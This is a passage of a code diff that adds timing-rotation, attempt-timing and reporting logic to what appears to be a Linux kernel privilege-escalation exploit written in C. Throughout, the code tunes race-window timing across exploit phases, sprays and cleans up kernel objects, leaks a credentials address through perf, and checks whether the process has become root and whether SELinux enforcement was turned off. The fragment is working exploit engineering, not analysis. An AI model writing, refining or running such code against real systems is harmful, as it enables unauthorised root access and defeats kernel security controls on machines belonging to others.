+					       "attempts)\n",
+					       g_tune_frozen_stage + 1,
+					       g_tune_stage_count, ws->name,
+					       (unsigned long long)ws->timer_ns,
+					       (unsigned long long)ws->spin_base_ns,
+					       (unsigned long long)tune_spin_last(
+						       ws->spin_base_ns,
+						       ws->spin_step_ns,
+						       ws->spin_period),
+					       (unsigned long long)ws->spin_step_ns,
+					       (unsigned long long)ws->spin_period,
+					       (unsigned long long)after);
+				}
+			}
+		}
+		if (g_phase == 2 && g_phase2_rot_active &&
+		    g_tune_frozen_stage >= 0 &&
+		    g_tune_frozen_stage < g_tune_stage_count) {
+			const struct tune_stage *ws =
+				&g_tune_stages[g_tune_frozen_stage];
+			uint64_t cycle = PHASE2_ROTATE_MAIN_ATTEMPTS +
+					 PHASE2_ROTATE_ALT_ATTEMPTS;
+			uint64_t pos = ((uint64_t)i -
+					g_phase2_rot_cycle_start) % cycle;
+			int band = pos < PHASE2_ROTATE_MAIN_ATTEMPTS ? 0 : 1;
+
+			if (band != g_phase2_rot_band) {
+				if (band == 0) {
+					tune_apply_profile(ws);
+					printf("[+] phase2 timing rotation: "
+					       "band='%s' timer_ns=%llu "
+					       "spin=%llu..%llu step=%llu "
+					       "period=%llu (%d attempts)\n",
+					       ws->name,
+					       (unsigned long long)ws->timer_ns,
+					       (unsigned long long)ws->spin_base_ns,
+					       (unsigned long long)tune_spin_last(
+						       ws->spin_base_ns,
+						       ws->spin_step_ns,
+						       ws->spin_period),
+					       (unsigned long long)ws->spin_step_ns,
+					       (unsigned long long)ws->spin_period,
+					       PHASE2_ROTATE_MAIN_ATTEMPTS);
+				} else {
+					struct tune_stage alt = {
+						"long-timer-probe", 8000, 6000,
+						25, 13
+					};
+
+					tune_apply_profile(&alt);
+					printf("[+] phase2 timing rotation: "
+					       "band='long-timer-probe' "
+					       "timer_ns=8000 spin=6000..6300 "
+					       "step=25 period=13 (%d attempts)\n",
+					       PHASE2_ROTATE_ALT_ATTEMPTS);
+				}
+				g_tune_stage_start = (uint64_t)i;
+				g_phase2_rot_band = band;
+			}
+		}
 		spin_index = i - (int)g_tune_stage_start;
 		bounce_before = g_bounce_count;
+		g_perf.attempts++;
+		t_attempt = rd_cnt();
 		r = make_attempt(spin_index);
 		if (r < 0)
 			printf("[!] attempt %d setup error\n", i);
+		t_cleanup = rd_cnt();
 		cleanup_spray();
+		t_cleanup_end = rd_cnt();
+		if (g_verbose) {
+			g_perf.cleanup_ticks += t_cleanup_end - t_cleanup;
+			g_perf.loop_ticks += t_cleanup_end - t_attempt;
+		}
 		if (g_phase == 1) {
 			if (read_enforce() == 0) {
 				g_phase1_attempt = i + 1;
@@ -3404,6 +3932,9 @@ int main(int argc, char **argv)
 					g_spin_step_ns = step;
 					g_spin_period = 5;
 					g_tune_stage_start = (uint64_t)i;
+					g_phase2_expanded = 0;
+					g_phase2_rot_active = 0;
+					g_phase2_rot_band = -1;
 					printf("[+] phase2 timing focus: timer_ns=%llu "
 					       "spin=%llu..%llu step=%llu period=5 "
 					       "(winning spin_ns=%llu)\n",
@@ -3414,6 +3945,7 @@ int main(int argc, char **argv)
 					       (unsigned long long)step,
 					       (unsigned long long)g_winning_spin_ns);
 				}
+				perf_report("phase1");
 				g_cred_addr = perf_cred_leak(2000);
 				if (!g_cred_addr) {
 					fprintf(stderr, "[-] cred leak failed\n");
@@ -3488,6 +4020,7 @@ int main(int argc, char **argv)
 			       read_enforce());
 		}
 	}
+	perf_report("end");
 	if (!rooted) {
 		if (getuid() == 0) {
 			fprintf(stderr, "[!] cap_bset raise did not complete after %d "
